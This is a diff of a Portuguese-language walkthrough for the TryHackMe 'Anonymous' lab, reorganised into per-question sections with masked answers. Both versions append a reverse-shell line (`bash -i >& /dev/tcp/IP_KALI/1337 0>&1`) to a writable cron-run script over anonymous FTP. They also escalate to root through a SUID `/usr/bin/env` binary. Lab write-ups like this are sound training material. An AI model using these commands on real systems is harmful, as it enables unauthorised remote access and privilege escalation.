@@ -2,32 +2,41 @@
 
 Sala: [Anonymous](https://tryhackme.com/room/anonymous) · Categoria: Challenge
 
-## Reconhecimento
+## Pergunta 1 - Q1, número de portas
 
-1. Inicie a Lab Machine e use a Kali na VPN. Rode `nmap -sC -sV -p- IP` e conte as portas abertas. Identifique FTP em 21 e SMB em 139/445.
-2. Liste os compartilhamentos com `smbclient -NL //IP` e anote o nome do compartilhamento de imagens. Se quiser, examine o conteúdo com `smbclient -N //IP/NOME`.
+Inicie a Lab Machine e use a Kali pela VPN. Execute `nmap -sC -sV -p- IP` e conte somente as portas marcadas `open`, sem incluir estados filtrados.
 
-## Acesso inicial
+Resposta: `...`
 
-3. Entre no FTP com o usuário `anonymous`. A pasta `scripts` contém `clean.sh`, uma nota e um log. Baixe os arquivos e verifique que o script é executado periodicamente e aceita escrita.
-4. Acrescente a `clean.sh` uma linha de shell reverso apontando para o IP da Kali e uma porta de escuta. Por exemplo, `bash -i >& /dev/tcp/IP_KALI/1337 0>&1`. Deixe `nc -nlvp 1337` ouvindo e envie o script por FTP com `put clean.sh`.
-5. Quando o script agendado executar, examine o diretório pessoal de `namelessone` e leia `user.txt`.
+## Pergunta 2 - Q2, primeiro serviço
 
-## Elevação de privilégios
+No mesmo resultado do Nmap, leia o nome do serviço da porta 21. Confira-o pela conexão anônima antes de usar seus arquivos na exploração.
 
-6. Enumere arquivos SUID com `find / -perm -4000 2>/dev/null`. O binário `/usr/bin/env` pode iniciar um shell com os privilégios do proprietário: `/usr/bin/env /bin/sh -p`.
-7. Confirme o usuário com `id`, leia `/root/root.txt` e encerre a Lab Machine.
+Resposta: `f...`
 
-## Perguntas e respostas mascaradas
+## Pergunta 3 - Q3, segundo serviço
 
-| Tarefa | # | Pergunta | Resposta mascarada |
-| --- | --- | --- | --- |
-| - | 1 | Q1 - número de portas | `...` |
-| - | 2 | Q2 - serviço | `f...` |
-| - | 3 | Q3 - serviço | `s...` |
-| - | 4 | Q4 - compartilhamento | `pi...` |
-| - | 5 | Q5 - flag do usuário | `90d...` |
-| - | 6 | Q6 - flag de root | `4d9...` |
+Ainda no Nmap, identifique o serviço das portas 139/445. Confirme que ele lista compartilhamentos com `smbclient -NL //IP`.
+
+Resposta: `s...`
+
+## Pergunta 4 - Q4, compartilhamento
+
+Leia os nomes devolvidos por `smbclient -NL //IP` e anote o compartilhamento de imagens. Examine-o com `smbclient -N //IP/<NOME>` para confirmar que escolheu a entrada correta.
+
+Resposta: `p...`
+
+## Pergunta 5 - Q5, flag do usuário
+
+Entre no FTP como `anonymous`. A pasta `scripts` contém `clean.sh`, uma nota e um log. Baixe-os, confira que o script aceita escrita e é executado periodicamente. Acrescente uma linha de shell reverso apontando para a Kali, por exemplo `bash -i >& /dev/tcp/IP_KALI/1337 0>&1`. Abra `nc -nlvp 1337`, envie o script por FTP com `put clean.sh` e aguarde a execução. Na shell recebida, leia `/home/namelessone/user.txt`.
+
+Resposta: `90d...`
+
+## Pergunta 6 - Q6, flag de root
+
+Enumere SUID com `find / -perm -4000 2>/dev/null`. O binário `/usr/bin/env` permite iniciar `/bin/sh -p` com privilégios elevados. Confirme com `id`, leia `/root/root.txt` e encerre a Lab Machine.
+
+Resposta: `4d9...`
 
 ## Arquivos auxiliares
 
